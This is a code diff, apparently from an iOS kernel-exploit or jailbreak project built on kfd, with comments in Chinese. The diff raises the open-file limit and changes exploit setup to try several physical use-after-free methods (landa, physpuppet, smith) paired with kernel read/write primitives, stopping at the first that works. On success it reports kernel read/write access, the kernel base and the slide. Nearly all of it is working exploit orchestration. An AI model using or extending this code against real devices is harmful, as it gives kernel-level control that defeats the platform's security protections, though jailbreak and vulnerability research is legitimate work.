@@ -9,6 +9,7 @@
 #include <stdlib.h>
 #include <string.h>
 #include <stdint.h>
+#include <sys/resource.h>
 
 #include "fun/krw.h"
 #include "kpf/patchfinder.h"
@@ -51,20 +52,33 @@ const char *obs_kernel_init(void)
         return g_status;
     }
 
-    // iOS 16.0 - 16.3 用 physpuppet
-    uint64_t puaf = OBS_PUAF_PHYSPUPPET;
-    uint64_t kread_m = OBS_KREAD_KQUEUE;
-    uint64_t kwrite_m = OBS_KWRITE_DUP;
+    // kfd 要求较高的 fd 上限，否则 PUAF 阶段会失败/卡住
+    struct rlimit rl;
+    if (getrlimit(RLIMIT_NOFILE, &rl) == 0) {
+        rl.rlim_cur = rl.rlim_max;
+        setrlimit(RLIMIT_NOFILE, &rl);
+    }
 
-    if (setjmp(g_jb) == 0) {
-        g_jb_active = 1;
-        g_kfd = do_kopen(2048, puaf, kread_m, kwrite_m);
-        g_jb_active = 0;
-    } else {
-        g_jb_active = 0;
-        g_kfd = 0;
-        snprintf(g_status, sizeof(g_status), "kopen 失败（漏洞不适用或已修补）");
-        return g_status;
+    // 按成功率排序，逐个尝试（kfund 默认是 landa + sem_open + sem_open）
+    struct { int puaf; int kread; int kwrite; unsigned pages; const char *name; } tries[] = {
+        { OBS_PUAF_LANDA,      OBS_KREAD_SEM, OBS_KWRITE_SEM, 2048, "landa+sem" },
+        { OBS_PUAF_PHYSPUPPET, OBS_KREAD_SEM, OBS_KWRITE_SEM, 2048, "physpuppet+sem" },
+        { OBS_PUAF_PHYSPUPPET, OBS_KREAD_KQUEUE, OBS_KWRITE_DUP, 1024, "physpuppet+kqueue" },
+        { OBS_PUAF_SMITH,      OBS_KREAD_SEM, OBS_KWRITE_SEM, 1024, "smith+sem" },
+    };
+    int tryCount = (int)(sizeof(tries) / sizeof(tries[0]));
+    const char *used = "none";
+
+    for (int i = 0; i < tryCount && !g_kfd; i++) {
+        if (setjmp(g_jb) == 0) {
+            g_jb_active = 1;
+            g_kfd = do_kopen(tries[i].pages, tries[i].puaf, tries[i].kread, tries[i].kwrite);
+            g_jb_active = 0;
+        } else {
+            g_jb_active = 0;
+            g_kfd = 0;
+        }
+        if (g_kfd) used = tries[i].name;
     }
 
     if (!g_kfd) {
@@ -85,7 +99,8 @@ const char *obs_kernel_init(void)
         return g_status;
     }
 
-    snprintf(g_status, sizeof(g_status), "内核读写就绪 · kfd=0x%llx · kbase=0x%llx · slide=0x%llx",
+    snprintf(g_status, sizeof(g_status), "内核读写就绪 [%s] · kfd=0x%llx · kbase=0x%llx · slide=0x%llx",
+             used,
              (unsigned long long)g_kfd,
              (unsigned long long)kbase,
              (unsigned long long)get_kslide());
